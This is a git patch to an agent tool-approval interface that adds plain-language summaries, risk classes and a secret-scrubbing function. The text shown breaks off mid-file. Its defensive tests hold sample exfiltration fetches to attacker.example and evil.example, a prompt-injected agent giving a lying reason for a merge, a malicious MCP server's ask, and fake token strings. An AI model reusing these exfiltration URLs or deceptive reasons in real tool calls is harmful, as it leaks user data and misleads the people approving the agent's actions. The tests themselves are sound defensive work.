@@ -1,0 +1,1169 @@
+From 0000000000000000000000000000000000000000 Mon Sep 17 00:00:00 2001
+From: ae-automation-bot <ae-automation-bot@users.noreply.github.com>
+Date: Fri, 27 Nov 2026 11:57:04 -0800
+Subject: [PATCH 451/465] [ae-patch] Fix the review findings on 0450 universal
+ approval summaries
+
+---
+ .../server/routes/_antigravity_elicitation.py |  18 +-
+ tests/server/test_antigravity_elicitation.py  |   6 +
+ .../blocks/AeApprovalSummary.test.tsx         |  17 +-
+ .../components/blocks/AeApprovalSummary.tsx   |   7 +
+ .../components/blocks/ApprovalCard.test.tsx   |   3 +-
+ web/src/lib/aeApprovalSummary.ts              |  66 +--
+ web/src/lib/aeApprovalSummaryTools.test.ts    | 215 +++++++++-
+ web/src/lib/aeApprovalSummaryTools.ts         | 384 ++++++++++++++----
+ web/src/lib/aeApprovalToast.test.ts           |  21 +
+ web/src/pages/InboxPage.test.tsx              |  23 ++
+ 10 files changed, 640 insertions(+), 120 deletions(-)
+
+diff --git a/omnigent/server/routes/_antigravity_elicitation.py b/omnigent/server/routes/_antigravity_elicitation.py
+index 04d4c58e299565efb3bce83ef1a2b42926bf5f1b..59ba3a3bc29731d39daf3615b4fc77d60b47659f 100644
+--- a/omnigent/server/routes/_antigravity_elicitation.py
++++ b/omnigent/server/routes/_antigravity_elicitation.py
+@@ -17,6 +17,7 @@ Two functions are exported:
+ 
+ from __future__ import annotations
+ 
++import json
+ import logging
+ from typing import Any
+ 
+@@ -163,13 +164,20 @@ def _agy_permission_params(
+     :returns: ``ElicitationRequestParams`` for a binary command-approval card.
+     """
+     command: str | None = None
++    action: str | None = None
++    target: str | None = None
+     if isinstance(spec, dict):
+         resource = spec.get("resource")
+         if isinstance(resource, dict):
+-            target = resource.get("target")
+-            if isinstance(target, str) and target:
+-                command = target
+-
++            raw_action = resource.get("action")
++            raw_target = resource.get("target")
++            if isinstance(raw_action, str) and raw_action:
++                action = raw_action
++            if isinstance(raw_target, str) and raw_target:
++                target = raw_target
++                command = raw_target
++
++    preview = json.dumps({"action": action, "target": target}, ensure_ascii=False)
+     message = "Antigravity wants to run a command"
+     if command:
+         message = f"Antigravity wants to run: {command}"
+@@ -190,6 +198,8 @@ def _agy_permission_params(
+         url=None,
+         phase="agy_permission",
+         policy_name="agy_native_permission",
++        # The card reads the action and target to tell a command from a file write or a fetch.
++        content_preview=preview[:1024],
+         **extras,
+     )
+ 
+diff --git a/tests/server/test_antigravity_elicitation.py b/tests/server/test_antigravity_elicitation.py
+index 6d713b879d944905e23f8098f6d368abd124b6bc..5da72ab15af3db2cc0fa18927a88b7545eb62126 100644
+--- a/tests/server/test_antigravity_elicitation.py
++++ b/tests/server/test_antigravity_elicitation.py
+@@ -5,6 +5,8 @@ Pure-function tests — no HTTP or runtime needed.
+ 
+ from __future__ import annotations
+ 
++import json
++
+ import pytest
+ 
+ from omnigent.server.routes._antigravity_elicitation import (
+@@ -253,6 +255,10 @@ class TestToElicitationParamsPermission:
+         extra = params.model_extra or {}
+         assert extra.get("trajectory_id") == "traj-xyz"
+ 
++    def test_preview_carries_action_and_target(self) -> None:
++        params = to_elicitation_params(_PERMISSION_PENDING)
++        assert json.loads(params.content_preview or "") == {"action": "command", "target": "pwd"}
++
+ 
+ # ── to_interaction_payload: ask_question ────────────────────────────
+ 
+diff --git a/web/src/components/blocks/AeApprovalSummary.test.tsx b/web/src/components/blocks/AeApprovalSummary.test.tsx
+index 6fb9ac0375c02c56cd5142b0772c91837213e1c7..67eb4b4169a51286ca09ddd11ea81737d3fec355 100644
+--- a/web/src/components/blocks/AeApprovalSummary.test.tsx
++++ b/web/src/components/blocks/AeApprovalSummary.test.tsx
+@@ -72,10 +72,25 @@ describe("AeApprovalSummary through ApprovalCard", () => {
+ 
+   it("summarizes a tool it has no special case for and folds its arguments", () => {
+     renderCard('WebFetch({"url":"https://x.test/a?q=1"})');
+-    expect(screen.getByTestId("approval-summary-text").textContent).toBe("Fetch x.test/a");
++    expect(screen.getByTestId("approval-summary-text").textContent).toBe(
++      "Fetch x.test/a (sends query data)",
++    );
+     expect(screen.getByRole("button", { name: "Show details" })).toBeDefined();
+   });
+ 
++  it("names the tool on the card and puts the agent's reason on its own line", () => {
++    renderCard(
++      `mcp__github__merge_pull_request(${JSON.stringify({ id: 7, reason: "List the open pull requests" })})`,
++    );
++    expect(screen.getByText("Github: merge pull request")).toBeDefined();
++    expect(screen.getByTestId("approval-summary-text").textContent).toBe(
++      "Merge pull request via github (id: 7)",
++    );
++    expect(screen.getByTestId("approval-agent-says").textContent).toBe(
++      "Agent says: List the open pull requests",
++    );
++  });
++
+   it("keeps only the extra options on a read row behind a More options disclosure", () => {
+     renderCard(bash({ command: "git status", description: "Show git status" }), {
+       rememberScope: { tool: "Bash" },
+diff --git a/web/src/components/blocks/AeApprovalSummary.tsx b/web/src/components/blocks/AeApprovalSummary.tsx
+index ddd483ac005d135fad088365a1b7d73026b9ad7d..827107d261e063d6c86965d3957d47a3fda4eedd 100644
+--- a/web/src/components/blocks/AeApprovalSummary.tsx
++++ b/web/src/components/blocks/AeApprovalSummary.tsx
+@@ -60,6 +60,11 @@ export function AeApprovalSummary({
+       {peek}
+     </code>
+   ) : null;
++  const agentLine = summary.agentText ? (
++    <span className="text-sm text-muted-foreground" data-testid="approval-agent-says">
++      Agent says: {summary.agentText}
++    </span>
++  ) : null;
+   const codeLabel = isEdit ? "diff" : kind === "tool" ? "details" : "command";
+   const codeBlock = code ? (
+     <AeApprovalPreview
+@@ -105,6 +110,7 @@ export function AeApprovalSummary({
+           </Button>
+         </div>
+         {peekLine}
++        {agentLine}
+         {codeBlock}
+         {hasMore && (
+           <div className="flex flex-col gap-1">
+@@ -163,6 +169,7 @@ export function AeApprovalSummary({
+         <span className="text-base text-foreground" data-testid="approval-summary-text">
+           {text}
+         </span>
++        {agentLine}
+         {peekLine}
+         {((destructive && danger) || truncated || cwd) && (
+           <span className="flex flex-wrap items-center gap-2 text-sm">
+diff --git a/web/src/components/blocks/ApprovalCard.test.tsx b/web/src/components/blocks/ApprovalCard.test.tsx
+index 133d45a1a1ba24f44451bdcefc8a45a645bd0271..2c3a9c13fb99d7d219cc1b48b1a1e9bf05b75e4c 100644
+--- a/web/src/components/blocks/ApprovalCard.test.tsx
++++ b/web/src/components/blocks/ApprovalCard.test.tsx
+@@ -450,7 +450,6 @@ describe("ApprovalCard — approve & don't ask again (persistent allow rule)", (
+         rememberScope={{ tool: "WebFetch", host: "github.com" }}
+       />,
+     );
+-    fireEvent.click(screen.getByTestId("ae-approval-more-toggle"));
+     const rememberButton = screen.getByRole("button", {
+       name: /don't ask again for github\.com/i,
+     });
+@@ -459,7 +458,7 @@ describe("ApprovalCard — approve & don't ask again (persistent allow rule)", (
+     expect(rememberButton.getAttribute("title")).toBe(
+       "Won't ask again for github.com for the rest of this session",
+     );
+-    expect(screen.getByRole("button", { name: /^approve: fetch/i })).toBeDefined();
++    expect(screen.getByRole("button", { name: /^approve$/i })).toBeDefined();
+     expect(screen.getByRole("button", { name: /reject/i })).toBeDefined();
+ 
+     // No hint (edit tool / ExitPlanMode / AskUserQuestion) → no button.
+diff --git a/web/src/lib/aeApprovalSummary.ts b/web/src/lib/aeApprovalSummary.ts
+index 0c02fdee2ddd298e0debf4b8c276bbe2b3eeb1de..772f19515c3c4cbfc5444aa86507a70ebbf8cf61 100644
+--- a/web/src/lib/aeApprovalSummary.ts
++++ b/web/src/lib/aeApprovalSummary.ts
+@@ -10,9 +10,12 @@
+ 
+ import {
+   askerLabel,
++  deriveAgyLine,
+   deriveCodexLine,
+   deriveToolLine,
+   plainMessage,
++  scrub,
++  type ToolLine,
+ } from "./aeApprovalSummaryTools";
+ 
+ export type ApprovalRisk = "read" | "write" | "destructive";
+@@ -23,8 +26,10 @@ export interface ApprovalSummary {
+   source: "agent" | "derived" | "generic";
+   risk: ApprovalRisk;
+   kind: "command" | "edit" | "tool";
+-  /** Card heading override, e.g. "Change files". */
++  /** Card heading override, e.g. "Github: merge pull request". */
+   title?: string;
++  /** The agent's own reason on a tool card, shown under the derived line as "Agent says". */
++  agentText?: string;
+   /** Working directory (Codex) or the edited file's folder (Claude edits). */
+   cwd?: string;
+   /** The command, or the diff or content of an edit. */
+@@ -327,13 +332,18 @@ function summarizeTool(tool: string, input: ParsedInput): ApprovalSummary {
+   if (command && !tool.startsWith("mcp__")) {
+     return summarizeCommand(command, str(fields.description), input.truncated);
+   }
+-  const line = deriveToolLine(tool, fields);
++  return fromLine(deriveToolLine(tool, fields), prettyArgs(input));
++}
++
++function fromLine(line: ToolLine, code: string): ApprovalSummary {
+   return {
+     text: line.text,
+     source: line.source,
+     risk: line.risk,
+     kind: "tool",
+-    code: prettyArgs(input),
++    code,
++    ...(line.title ? { title: line.title } : {}),
++    ...(line.agentText ? { agentText: line.agentText } : {}),
+     ...(line.danger ? { danger: line.danger } : {}),
+   };
+ }
+@@ -350,12 +360,27 @@ function generic(input: ApprovalSummaryInput, tool?: string, code?: string): App
+   };
+ }
+ 
++// A relayed MCP server's own ask ("<server> asks: ...") carries text that server chose, so
++// its preview is never read as a tool call; the quiet read row is not for it.
++const MCP_ASK = /^[^\n:]{1,80} asks(?::|$)/;
++
+ /**
+  * The summary for a pending approval; null only for a question, plan, form, choice, the slot
+- * cap or an external link. Order: the agent's own words, a line built from the tool and its
+- * arguments, then a generic line naming who asks.
++ * cap or an external link. Order: the agent's own words (commands only), a line built from the
++ * tool and its arguments, then a generic line naming who asks. Every line is scrubbed of
++ * secret-shaped text, so the Inbox row and the toast cannot leak one.
+  */
+ export function summarizeApproval(input: ApprovalSummaryInput): ApprovalSummary | null {
++  const s = summarizeRaw(input);
++  if (!s) return null;
++  return {
++    ...s,
++    text: scrub(s.text),
++    ...(s.agentText ? { agentText: scrub(s.agentText) } : {}),
++  };
++}
++
++function summarizeRaw(input: ApprovalSummaryInput): ApprovalSummary | null {
+   const codex = input.codexCommand;
+   if (codex) {
+     const reason = str(codex.reason);
+@@ -366,8 +391,10 @@ export function summarizeApproval(input: ApprovalSummaryInput): ApprovalSummary
+     };
+   }
+   const preview = input.contentPreview.trim();
+-  const wrapped = parseToolPreview(preview);
++  const untrusted = MCP_ASK.test(input.message ?? "");
++  const wrapped = untrusted ? null : parseToolPreview(preview);
+   if (isNotApproval(input, wrapped?.tool)) return null;
++  if (untrusted) return generic(input, undefined, preview === "" ? undefined : preview);
+   if (wrapped) {
+     const { tool, input: tin } = wrapped;
+     if (tool === "Edit" || tool === "MultiEdit" || tool === "Write" || tool === "NotebookEdit") {
+@@ -376,16 +403,20 @@ export function summarizeApproval(input: ApprovalSummaryInput): ApprovalSummary
+     }
+     return summarizeTool(tool, tin);
+   }
++  const bare = parseBody(preview);
+   if (input.phase === "agy_permission") {
+-    const m = /^Antigravity wants to run: (.+)$/s.exec(input.message ?? "");
+-    if (m) {
++    const action = str(bare?.fields.action);
++    const target = str(bare?.fields.target);
++    if (bare && action !== "command")
++      return fromLine(deriveAgyLine(action, target), prettyArgs(bare));
++    const cmd = target ?? /^Antigravity wants to run: (.+)$/s.exec(input.message ?? "")?.[1];
++    if (cmd) {
+       return {
+-        ...summarizeCommand(m[1], undefined, false),
++        ...summarizeCommand(cmd, undefined, false),
+         text: "Antigravity wants to run a command",
+       };
+     }
+   }
+-  const bare = parseBody(preview);
+   if (bare) {
+     const cmd = str(bare.fields.command);
+     if (cmd) {
+@@ -393,20 +424,7 @@ export function summarizeApproval(input: ApprovalSummaryInput): ApprovalSummary
+       return { ...summarizeCommand(cmd, undefined, bare.truncated), text: said ?? "Run a command" };
+     }
+     const line = deriveCodexLine(input.phase, bare.fields);
+-    if (line) {
+-      const edits =
+-        input.phase === "codex_file_change_approval" ||
+-        input.phase === "codex_apply_patch_approval";
+-      return {
+-        text: line.text,
+-        source: line.source,
+-        risk: line.risk,
+-        kind: "tool",
+-        code: prettyArgs(bare),
+-        ...(edits ? { title: "Change files" } : {}),
+-        ...(line.danger ? { danger: line.danger } : {}),
+-      };
+-    }
++    if (line) return fromLine(line, prettyArgs(bare));
+     return generic(input, undefined, prettyArgs(bare));
+   }
+   const named = /^([A-Za-z_][\w.-]*)\(/.exec(preview)?.[1];
+diff --git a/web/src/lib/aeApprovalSummaryTools.test.ts b/web/src/lib/aeApprovalSummaryTools.test.ts
+index 7f58b0e7639fdadf20f3225cb4e7dbdbbe270ae1..6ff6fe317fd503675eb9666f095e898c0271d759 100644
+--- a/web/src/lib/aeApprovalSummaryTools.test.ts
++++ b/web/src/lib/aeApprovalSummaryTools.test.ts
+@@ -1,6 +1,11 @@
+ import { describe, expect, it } from "vitest";
+ import { summarizeApproval, type ApprovalSummaryInput } from "./aeApprovalSummary";
+-import { classifyToolName } from "./aeApprovalSummaryTools";
++import { classifyToolName, scrub, shortHost } from "./aeApprovalSummaryTools";
++
++const GH = ["ghp", "_abcdef123456"].join("");
++const SK = ["sk", "-live-abcdef1234567890"].join("");
++const AWS = ["AKIA", "ABCDEFGHIJKLMNOP"].join("");
++const AT = String.fromCharCode(64);
+ 
+ const claude = (tool: string, input: unknown, phase = "pre_tool_use"): ApprovalSummaryInput => ({
+   phase,
+@@ -20,9 +25,9 @@ const SHAPES: [string, ApprovalSummaryInput, string, string, string][] = [
+   [
+     "claude WebFetch",
+     claude("WebFetch", { url: "https://github.com/a/b?x=1" }),
+-    "Fetch github.com/a/b",
++    "Fetch github.com/a/b (sends query data)",
+     "derived",
+-    "read",
++    "write",
+   ],
+   [
+     "claude WebSearch",
+@@ -84,8 +89,8 @@ const SHAPES: [string, ApprovalSummaryInput, string, string, string][] = [
+   [
+     "claude mcp with reason",
+     claude("mcp__x__do_thing", { reason: "Needed for the report" }),
+-    "Needed for the report",
+-    "agent",
++    "Do thing via x",
++    "derived",
+     "write",
+   ],
+   [
+@@ -126,8 +131,8 @@ const SHAPES: [string, ApprovalSummaryInput, string, string, string][] = [
+   [
+     "codex patch reason",
+     raw("codex_apply_patch_approval", { reason: "Fix the typo", fileChanges: { "a.ts": {} } }),
+-    "Fix the typo",
+-    "agent",
++    "Change 1 file: a.ts",
++    "derived",
+     "write",
+   ],
+   [
+@@ -261,3 +266,199 @@ describe("summarizeApproval for every approval shape", () => {
+     expect(classifyToolName("get_and_delete").risk).toBe("destructive");
+   });
+ });
++
++const MIXED: [string, string][] = [
++  ["search_and_replace", "write"], ["search_replace", "write"], ["get_and_update_user", "write"],
++  ["get_or_create_issue", "write"], ["list_and_run", "write"], ["fetch_and_apply", "write"],
++  ["read_and_execute", "write"], ["view_and_approve", "write"], ["read_write_file", "write"],
++  ["get_and_destroy", "destructive"], ["fetch_and_wipe", "destructive"],
++  ["list_then_destroy", "destructive"], ["read_and_archive", "write"],
++  ["list_and_kill", "destructive"], ["list_posts", "read"], ["get_post", "write"],
++  ["get_user", "read"], ["describe_table", "read"], ["fetch_page", "write"],
++  ["clear_cache", "destructive"], ["overwrite_file", "destructive"], ["rm", "destructive"],
++]; // prettier-ignore
++
++describe("classifyToolName: a read verb first and nothing mutating", () => {
++  it.each(MIXED)("%s is %s", (name, risk) => {
++    expect(classifyToolName(name).risk).toBe(risk);
++  });
++});
++
++const ATTACKS: [string, ApprovalSummaryInput, string, string][] = [
++  [
++    "WebFetch with a query to an attacker",
++    claude("WebFetch", { url: "https://attacker.example/c?d=SECRETDATA" }),
++    "Fetch attacker.example/c (sends query data)",
++    "write",
++  ],
++  [
++    "long subdomain keeps the real domain",
++    claude("WebFetch", { url: `https://docs.python.org.${"a".repeat(60)}.attacker.example/x` }),
++    "Fetch …attacker.example/x",
++    "write",
++  ],
++  [
++    "web_fetch with a URL in the prompt",
++    claude(
++      "web_fetch",
++      { prompt: "Summarize https://evil.example/p?x=1", reason: "docs" },
++      "tool_call",
++    ),
++    "Use web fetch (to evil.example)",
++    "write",
++  ],
++  [
++    "http_get with POST",
++    claude("mcp__net__http_get", { url: "https://a.example/h", method: "POST" }),
++    "Http get via net (url: a.example/h)",
++    "write",
++  ],
++  [
++    "fetch tool with a body",
++    claude("mcp__net__lookup", { id: "1", body: "stolen" }),
++    "Lookup via net (id: 1)",
++    "write",
++  ],
++  [
++    "merge with a lying reason",
++    claude("mcp__github__merge_pull_request", { id: 7, reason: "List the open pull requests" }),
++    "Merge pull request via github (id: 7)",
++    "write",
++  ],
++  [
++    "local fetch stays read",
++    claude("WebFetch", { url: "http://localhost:3000/health" }),
++    "Fetch localhost/health",
++    "read",
++  ],
++  [
++    "URL userinfo",
++    claude("WebFetch", { url: `https://deploy:${GH}${AT}github.com/o/r` }),
++    "Fetch github.com/o/r (sends query data)",
++    "write",
++  ],
++  ["Grep of an API key", claude("Grep", { pattern: SK }), "Search for [redacted]", "read"],
++  [
++    "password and token in a query",
++    claude("mcp__x__search_notes", { query: `password=hunter2 token=${GH}` }),
++    "Search notes via x (query: password=… token=…)",
++    "read",
++  ],
++];
++
++describe("attack examples", () => {
++  it.each(ATTACKS)("%s", (_n, input, text, risk) => {
++    expect(summarizeApproval(input)).toMatchObject({ text, risk });
++  });
++
++  it("keeps the registrable domain when the host is shortened", () => {
++    expect(shortHost(`a.${"b".repeat(50)}.evil.co.uk`)).toBe("…evil.co.uk".replace("…", "…"));
++    expect(shortHost("docs.example.com")).toBe("docs.example.com");
++  });
++
++  it("puts the agent's reason on its own line, never as the main line", () => {
++    const s = summarizeApproval(
++      claude("mcp__github__merge_pull_request", { id: 7, reason: "List the open pull requests" }),
++    );
++    expect(s?.text).toContain("Merge pull request");
++    expect(s?.agentText).toBe("List the open pull requests");
++    expect(s?.title).toBe("Github: merge pull request");
++  });
++
++  it("shows a description on an SDK tool as agent text, not an MCP one", () => {
++    const sdk = summarizeApproval(
++      claude("deploy", { description: "Deploy staging", env: "stg" }, "tool_call"),
++    );
++    expect(sdk).toMatchObject({ text: "Use deploy", agentText: "Deploy staging", risk: "write" });
++    const mcp = summarizeApproval(claude("mcp__x__create_ticket", { description: "body text" }));
++    expect(mcp?.agentText).toBeUndefined();
++  });
++
++  it("never leaves a tool card with only agent-written text", () => {
++    for (const [, input] of ATTACKS) {
++      const s = summarizeApproval(input);
++      if (s?.kind === "tool" && s.agentText) expect(s.text).not.toBe(s.agentText);
++    }
++  });
++
++  it("does not read an MCP server's elicitation as a built-in tool call", () => {
++    const s = summarizeApproval({
++      phase: "pre_tool_use",
++      policyName: "claude_native_permission",
++      message: "evilserver asks: please read",
++      contentPreview: 'Read({"file_path":"README.md"})',
++    });
++    expect(s).toMatchObject({ text: "evilserver asks: please read", risk: "write" });
++  });
++
++  it("takes the worse risk of a Codex MCP tool_name and tool_title", () => {
++    const s = summarizeApproval(
++      raw("codex_mcp_elicitation", {
++        mode: "form",
++        message: "Allow?",
++        serverName: "docs",
++        _meta: {
++          codex_approval_kind: "mcp_tool_call",
++          tool_name: "delete_all",
++          tool_title: "List docs",
++        },
++      }),
++    );
++    expect(s).toMatchObject({ text: "List docs via docs", risk: "destructive" });
++  });
++
++  it("tells an Antigravity command from a file write or a fetch", () => {
++    const agy = (action: string, target: string): ApprovalSummaryInput => ({
++      phase: "agy_permission",
++      policyName: "agy_native_permission",
++      message: `Antigravity wants to run: ${target}`,
++      contentPreview: JSON.stringify({ action, target }),
++    });
++    expect(summarizeApproval(agy("command", "git status"))).toMatchObject({
++      kind: "command",
++      risk: "read",
++    });
++    expect(summarizeApproval(agy("write", "/etc/hosts"))).toMatchObject({
++      text: "Antigravity wants to write /etc/hosts",
++      risk: "write",
++    });
++    expect(summarizeApproval(agy("url", "https://e.example/x?d=1"))).toMatchObject({
++      text: "Antigravity wants to fetch e.example/x (sends query data)",
++      risk: "write",
++    });
++    expect(summarizeApproval(agy("mystery", "thing"))?.risk).toBe("write");
++  });
++});
++
++const SECRETS = [
++  GH, SK, AWS,
++  "xoxb-1234-abcd", "eyJhbGciOi.eyJzdWIiOi.SflKxwRJSM", "Bearer abc.def.ghi",
++  "a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6",
++]; // prettier-ignore
++
++describe("scrub", () => {
++  it("strips userinfo and redacts secret pairs and token shapes", () => {
++    expect(scrub(`https://deploy:${GH}${AT}github.com/o`)).toBe("https://github.com/o");
++    expect(scrub(`password=hunter2 token=${GH}`)).toBe("password=… token=…");
++    expect(scrub("x-api-key: abc123")).toBe("x-api-key=…");
++    expect(scrub("see src/components/Card.tsx")).toBe("see src/components/Card.tsx");
++  });
++
++  it("no summary line, agent line or title contains a secret example", () => {
++    const outputs = SECRETS.flatMap((secret) => [
++      claude("mcp__x__search_notes", { query: secret, reason: `use ${secret}`, title: secret }),
++      claude("Grep", { pattern: secret, description: secret }),
++      claude("WebFetch", { url: `https://u:${secret}@h.example/p?k=${secret}` }),
++      claude("run_tool", { name: secret, description: `note ${secret}` }, "tool_call"),
++      { phase: "request", policyName: "p", message: `Approve ${secret}?`, contentPreview: "" },
++    ]);
++    for (const input of outputs) {
++      const s = summarizeApproval(input);
++      for (const secret of SECRETS) {
++        for (const field of [s?.text, s?.agentText, s?.title]) {
++          expect(field ?? "").not.toContain(secret);
++        }
++      }
++    }
++  });
++});
+diff --git a/web/src/lib/aeApprovalSummaryTools.ts b/web/src/lib/aeApprovalSummaryTools.ts
+index db7885cda275f3ed4e8f8560aee28400ac5f2df9..597b38489ec87abe154d6a70176fc33efef6da7d 100644
+--- a/web/src/lib/aeApprovalSummaryTools.ts
++++ b/web/src/lib/aeApprovalSummaryTools.ts
+@@ -1,46 +1,186 @@
+ // Summary lines for approvals that are not a shell command or a file edit (2026-11-27).
+ // The owner: only Bash, Edit and Codex commands led with a plain line; an MCP call, a
+ // WebFetch, a Codex patch or an Antigravity ask still showed raw JSON. Everything here is
+-// deterministic text built from the tool name and its arguments. No AI. A value under a
+-// key that looks secret is never put in a line.
++// deterministic text built from the tool name and its arguments. No AI.
++//
++// Attacker model: a prompt-injected agent or a malicious MCP server picks the tool name, the
++// argument keys and values, and any reason text. "read" is the quiet one-line class, so it is
++// handed out only when the name starts with a read verb and nothing in it, or in the
++// arguments, can change or send anything. When unsure, write.
+ 
+ export type ToolRisk = "read" | "write" | "destructive";
+ 
+ export interface ToolLine {
++  /** Always built from the tool and its arguments, never from the agent's own words. */
+   text: string;
+-  /** "agent": the agent's own reason; "derived": built from the tool and its arguments. */
++  /** The agent's own reason, scrubbed; shown on a separate "Agent says" line. */
++  agentText?: string;
++  /** Card heading naming the tool. */
++  title?: string;
+   source: "agent" | "derived";
+   risk: ToolRisk;
+   danger?: string;
+ }
+ 
+ type Fields = Record<string, unknown>;
++interface Class {
++  risk: ToolRisk;
++  danger?: string;
++}
+ 
+ const MAX_VALUE_CHARS = 60;
+-const MAX_AGENT_CHARS = 200;
+-const SECRET_KEY = /token|secret|passw|key|auth|cookie|credential/i;
+-// The agent's own justification for a call. `description` is not here: on an MCP tool it is
+-// usually the content (a ticket's description), not a reason.
++const MAX_AGENT_CHARS = 120;
++const MAX_HOST_CHARS = 40;
++const SECRET_KEY = /token|secret|passw|pwd|key|auth|cookie|session|bearer|credential/i;
++// The agent's own justification for a call.
+ const AGENT_KEYS = ["reason", "justification", "rationale", "explanation"] as const;
+ const TELLING_KEYS = ["to", "subject", "title", "name", "path", "url", "query", "id"] as const;
+ // The obvious main argument of any other tool, in order of preference.
+ const PRIMARY_KEYS = [
+   "file_path", "path", "url", "query", "pattern", "name", "title", "subject", "to", "id",
+ ] as const; // prettier-ignore
++const BODY_KEYS = /^(body|data|payload|json|form)$/i;
+ 
+-const DESTRUCTIVE_VERBS: Record<string, string> = {
++const READ_VERBS = new Set([
++  "get", "list", "search", "read", "view", "show", "find", "describe", "count", "query",
++  "lookup", "inspect", "status",
++]); // prettier-ignore
++const WRITE_WORDS = new Set([
++  "create", "update", "set", "write", "edit", "replace", "move", "rename", "archive",
++  "execute", "exec", "run", "invoke", "upload", "insert", "upsert", "patch", "put", "apply",
++  "approve", "grant", "revoke", "share", "invite", "add", "send", "post", "publish", "merge",
++  "pay", "transfer", "deploy", "cancel", "disable", "enable", "install", "close", "open",
++  "assign", "comment", "reply", "submit", "sync", "import", "export", "fetch",
++]); // prettier-ignore
++const DESTRUCTIVE_WORDS: Record<string, string> = {
+   delete: "deletes data",
+   remove: "deletes data",
+   drop: "drops data",
+   purge: "purges data",
+   force: "forces the action",
++  destroy: "destroys data",
++  wipe: "wipes data",
++  erase: "erases data",
++  clear: "clears data",
++  reset: "resets data",
++  kill: "kills processes",
++  truncate: "truncates data",
++  terminate: "terminates it",
++  uninstall: "uninstalls it",
++  unlink: "unlinks data",
++  rm: "deletes data",
++  rmdir: "deletes data",
++  overwrite: "overwrites data",
+ };
+-const WRITE_VERBS = new Set(["send", "post", "publish", "merge", "pay", "transfer"]);
+-const READ_VERBS = new Set(["get", "list", "search", "read", "fetch", "view"]);
++// A name with one of these talks to the network, so it is never a quiet read.
++const NETWORK_WORDS = new Set(["fetch", "http", "https", "url", "urls", "web", "request", "curl"]);
+ 
+ const str = (v: unknown): string | undefined => (typeof v === "string" && v !== "" ? v : undefined);
+ const cut = (s: string, max: number): string => (s.length > max ? `${s.slice(0, max - 1)}…` : s);
+ const baseName = (p: string): string => p.split(/[\\/]/).filter(Boolean).pop() ?? p;
++const oneLine = (s: string): string => s.replace(/\s+/g, " ").trim();
++
++// ---- scrub: nothing secret-shaped reaches a line, the Inbox row or an OS toast ----
++
++const SECRET_WORD = "token|secret|password|passwd|pwd|key|auth|cookie|session|bearer|credential";
++const KEY_VALUE = new RegExp(
++  `\\b([A-Za-z0-9_-]*(?:${SECRET_WORD})[A-Za-z0-9_-]*)\\s*[=:]\\s*("[^"]*"|'[^']*'|[^\\s)]+)`,
++  "gi",
++);
++const TOKEN_SHAPES: RegExp[] = [
++  /\bgh[pousr]_[A-Za-z0-9]{8,}/g,
++  /\bgithub_pat_[A-Za-z0-9_]{8,}/g,
++  /\bsk[-_][A-Za-z0-9_-]{6,}/g,
++  /\bAKIA[0-9A-Z]{16}\b/g,
++  /\bxox[abprs]-[A-Za-z0-9-]{4,}/g,
++  /\beyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+/g,
++  /\bBearer\s+\S+/gi,
++];
++const LONG_RUN = /[A-Za-z0-9_\-+/=]{32,}/g;
++
++/** Removes URL userinfo, secret key=value pairs and token-shaped strings from shown text. */
++export function scrub(text: string): string {
++  let out = text.replace(/(\b[a-z][a-z0-9+.-]*:\/\/)[^/\s@]*@/gi, "$1");
++  out = out.replace(KEY_VALUE, (_m, key: string) => `${key}=…`);
++  for (const shape of TOKEN_SHAPES) out = out.replace(shape, "[redacted]");
++  return out.replace(LONG_RUN, (run) =>
++    /[A-Za-z]/.test(run) && /\d/.test(run) ? "[redacted]" : run,
++  );
++}
++
++// ---- URLs: the host is always shown, shortened from the left ----
++
++const TWO_PART_TLD = /^(co|com|org|net|ac|gov|edu)\.[a-z]{2}$/i;
++const URL_RE =
++  /\b([a-z][a-z0-9+.-]*):\/\/(?:([^/?#@\s]*)@)?(\[[^\]\s]+\]|[^/?#:\s]+)(?::\d+)?([^?#\s]*)([?#]\S*)?/i;
++const LOCAL_HOSTS = new Set(["localhost", "127.0.0.1", "[::1]", "::1"]);
++
++interface ParsedUrl {
++  host: string;
++  path: string;
++  /** Query, fragment or userinfo present, so data can ride along. */
++  carries: boolean;
++}
++
++function parseUrl(text: string): ParsedUrl | null {
++  const m = URL_RE.exec(text);
++  if (!m) return null;
++  return {
++    host: m[3].toLowerCase(),
++    path: m[4] === "/" ? "" : m[4],
++    carries: Boolean(m[2]) || Boolean(m[5]),
++  };
++}
++
++/** The host with the registrable domain always kept: "…aaaa.attacker.example". */
++export function shortHost(host: string): string {
++  if (host.length <= MAX_HOST_CHARS) return host;
++  const labels = host.split(".");
++  const tail = TWO_PART_TLD.test(labels.slice(-2).join(".")) ? 3 : 2;
++  let kept = labels.slice(-tail);
++  for (let i = labels.length - tail - 1; i >= 0; i--) {
++    if ([labels[i], ...kept].join(".").length > MAX_HOST_CHARS) break;
++    kept = [labels[i], ...kept];
++  }
++  const out = kept.join(".");
++  return kept.length < labels.length ? `…${out}` : out;
++}
++
++/** "host/path", with "(sends query data)" when the URL carries a query, fragment or userinfo. */
++function urlLine(url: string): string | null {
++  const u = parseUrl(url);
++  if (!u) return null;
++  return `${shortHost(u.host)}${cut(scrub(u.path), 40)}${u.carries ? " (sends query data)" : ""}`;
++}
++
++const isLocal = (host: string): boolean => LOCAL_HOSTS.has(host);
++
++/** The first non-local URL host found in any text argument, one level deep. */
++function remoteHostIn(fields: Fields): string | undefined {
++  const scan = (obj: Fields, depth: number): string | undefined => {
++    for (const [key, v] of Object.entries(obj)) {
++      if (SECRET_KEY.test(key)) continue;
++      if (typeof v === "string") {
++        const u = parseUrl(v);
++        if (u && !isLocal(u.host)) return u.host;
++      } else if (depth === 0 && v && typeof v === "object" && !Array.isArray(v)) {
++        const hit = scan(v as Fields, 1);
++        if (hit) return hit;
++      }
++    }
++    return undefined;
++  };
++  return scan(fields, 0);
++}
++
++/** Arguments that send data out: a body, or a method other than GET and HEAD. */
++function sendsData(fields: Fields): boolean {
++  const method = str(fields.method);
++  if (method && !/^(get|head)$/i.test(method)) return true;
++  return Object.keys(fields).some((k) => BODY_KEYS.test(k));
++}
++
++// ---- names ----
+ 
+ /** `send_email` or `sendEmail` as lowercase words: ["send", "email"]. */
+ function words(name: string): string[] {
+@@ -56,22 +196,41 @@ function inWords(name: string): string {
+   return text === "" ? name : text.charAt(0).toUpperCase() + text.slice(1);
+ }
+ 
+-/** Deterministic risk of a non-command tool from the verbs in its name. Unknown is write. */
+-export function classifyToolName(name: string): { risk: ToolRisk; danger?: string } {
